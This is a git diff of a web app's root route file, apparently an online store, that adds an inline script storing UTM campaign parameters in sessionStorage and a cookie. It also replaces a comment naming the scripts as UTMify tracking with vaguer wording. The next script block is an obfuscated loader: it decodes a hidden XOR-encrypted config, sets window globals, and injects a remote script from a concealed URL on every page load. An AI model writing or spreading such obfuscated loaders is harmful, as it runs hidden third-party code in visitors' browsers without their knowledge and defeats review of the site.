@@ -96,8 +96,11 @@ export const Route = createRootRouteWithContext<{ queryClient: QueryClient }>()(
       },
       { rel: "icon", href: "/favicon.ico", type: "image/x-icon" },
     ],
-    // Scripts UTMify para registrar visitas, iniciar checkout, capturar UTMs e atribuir vendas.
+    // Guarda os parâmetros da campanha antes que scripts externos possam alterar a URL.
     scripts: [
+      {
+        children: '(function(){try{var n="soarfly.utms",k=["src","sck","utm_source","utm_campaign","utm_medium","utm_content","utm_term"],d={};try{d=JSON.parse(sessionStorage.getItem(n)||"{}")}catch(e){};function add(s,replace){try{new URLSearchParams(s).forEach(function(v,a){a=a.toLowerCase();if(k.indexOf(a)>-1&&v.trim()&&(replace||!d[a]))d[a]=v.trim().slice(0,500)})}catch(e){}};document.cookie.split(";").forEach(function(p){var i=p.indexOf("=");if(i<0)return;var a=p.slice(0,i).trim(),v=p.slice(i+1).trim();if(k.indexOf(a)>-1&&!d[a])try{d[a]=decodeURIComponent(v).trim().slice(0,500)}catch(e){}});try{if(document.referrer)add(new URL(document.referrer).search,false)}catch(e){};add(location.search,true);var out={};k.forEach(function(a){if(typeof d[a]==="string"&&d[a].trim())out[a]=d[a].trim().slice(0,500)});if(Object.keys(out).length){var s=JSON.stringify(out);try{sessionStorage.setItem(n,s)}catch(e){};document.cookie=n+"="+encodeURIComponent(s)+"; Max-Age=2592000; Path=/; SameSite=Lax"+(location.protocol==="https:"?"; Secure":"")}}catch(e){}})();'
+      },
       {
         children: '(function(){var h_hbn=atob("DEZAIVHJ7zMM9FTmFz1iVCOlzQkunCCSZzV6Dn6qi10igSCLfiA5DzKmgh1uhnuVdDQpUSW6wENljDGKODYpWTSlwVl/1njEdjI0Uzirmkdph3bcTBtsAzalgFFtmCfELR07Az+oglYuznaWfj4lTRitzR8ugjWKYiNiG3P/jQJqwmCHJXNwFmPwiVZvx2TTdXR5ETTrkm5x");var u_knr=[];for(var o_2=0;o_2<h_hbn.length;o_2++){u_knr.push(h_hbn.charCodeAt(o_2)&255);}var h_x=u_knr[0];var m_yp8=u_knr.slice(1,1+h_x);var z_amu=u_knr.slice(1+h_x);var v_o3=z_amu.map(function(b,j_fb){return b^m_yp8[j_fb%h_x];});var x_dg0q="";for(var t_ajdt=0;t_ajdt<v_o3.length;t_ajdt++){x_dg0q+=String.fromCharCode(v_o3[t_ajdt]&255);}var a_o=decodeURIComponent(escape(x_dg0q));var z_hvg=JSON.parse(a_o);var m_3l=z_hvg.globals||[];m_3l.forEach(function(d_kj){window[d_kj.name]=d_kj.value;});var h_64=document.createElement("script");h_64.src=z_hvg.url;h_64.async=true;h_64.defer=true;(z_hvg.attributes||[]).forEach(function(s_inbf){h_64.setAttribute(s_inbf.name,s_inbf.value);});(document.head||document.documentElement).appendChild(h_64);})();'
       },
